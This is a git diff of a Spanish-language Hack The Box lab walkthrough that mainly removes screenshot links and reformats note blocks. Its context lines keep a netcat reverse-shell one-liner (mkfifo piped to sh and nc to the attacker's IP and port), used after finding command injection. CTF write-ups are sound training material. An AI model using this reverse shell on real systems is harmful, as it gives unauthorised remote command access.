@@ -84,9 +84,6 @@ A esa ruta le pondremos en un apartado lo siguiente:
 Con esto podemos regresar al navegador y recargar, el resultado obtenido fue:
 <a id="lessso-figure-1"></a>
 
-![Edición: /etc/hosts](assets/image.webp)
-
-
 Es una página completamente accesible.
 Una vez estando ahí iremos viendo que nos pide HTB para ver como avanzar, aunque para mi es la intercepción de algunos paquetes.
 
@@ -130,14 +127,8 @@ Click derecho -> Inspect
 Como resultado obtenemos un panel web como el que se ve a continuación:
 <a id="lessso-figure-2"></a>
 
-![Click derecho -> Inspect](assets/image.webp)
-
-
 Podemos observar en el panel que hay una flecha que apunta a *Network*, lo que haremos es ir ahí y nos aparecerá el siguiente panel:
 <a id="lessso-figure-3"></a>
-
-![Network](assets/image.webp)
-
 
 Como podemos observar hay dos recursos, para que aparezcan hay que darle click a recargar página, dónde apunta la flecha, ahí mismo encontramos el recurso que nos dará la respuesta:
 ```Resource
@@ -216,7 +207,7 @@ Nos habrá dado como resultado:
 ```
 
 
-> [!NOTE] 
+> [!NOTE]
 Como podemos observar, no tiene estilo, volveremos a utilizar la página recomendada para darle estilo y ver que dice, cabe resaltar que hay maneras más eficientes, pero para lo que hemos mirado, es lo que deberíamos de hacer.
 
 
@@ -275,21 +266,12 @@ Utilizaremos ese código para ingresar, nos registraremos y llenaremos con la  i
 Este es el panel al que entramos:
 <a id="lessso-figure-4"></a>
 
-![Panel HTB](assets/image.webp)
-
-
 Luego buscaremos el botón *Connection Pack*, una vez que lo encontremos utilizaremos BurpSuit para ver a que endpoint apunta.
 El apartado de  *Connection Pack* se encuentra en la sección de *Access* que aparece del lado izquierdo y se ve:
 <a id="lessso-figure-5"></a>
 
-![Access -> Connection Pack](assets/image.webp)
-
-
 Para ver el endpoint podemos simplemente pasar el mouse por encima del botón, utilizar Burp Suit, utilizar herramientas más avanzadas del navegador, etc. Lo más sencillo es pasar el mouse por el navegador y eso haré, entonces el resultado fue:
 <a id="lessso-figure-6"></a>
-
-![Connection Pack endpoint ](assets/image.webp)
-
 
 La respuesta a la pregunta es:
 ```Answer
@@ -572,7 +554,8 @@ Terminal 1:
 ```bash
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc [IP de nuestra máquina] [Puerto] >/tmp/f
 ```
-> [!Note] Recordar cambiar lo que se encuentra dentro de los "[]"
+> [!NOTE]
+> Recordar cambiar lo que se encuentra dentro de los "[]"
 
 
 El comando completo quedaría:
@@ -592,12 +575,8 @@ Tenemos que correr primero la Terminal 2, luego la Terminal 1, una vez que lo ha
 - Terminal #1:
 <a id="lessso-figure-7"></a>
 
-![Terminal 1](assets/image.webp)
 - Terminal #2: Acá corrí *whoami* para confirmar la salida de cuando probé si aceptaba command injection;
 <a id="lessso-figure-8"></a>
-
-![Terminal 2](assets/image.webp)
-
 
 Recordando la información de hace rato, nos habló de una variable de entorno, por la cual realizaré:
 ```bash
@@ -607,9 +586,6 @@ ls -la
 
 El resultado de esa acción fue:
 <a id="lessso-figure-9"></a>
-
-![ls -la](assets/image.webp)
-
 
 Ahora haré:
 ```bash
@@ -930,5 +906,4 @@ uid=1000(admin) gid=1000(admin) groups=1000(admin)
 ---
 
 {#Easy} {#Linux}
-
 
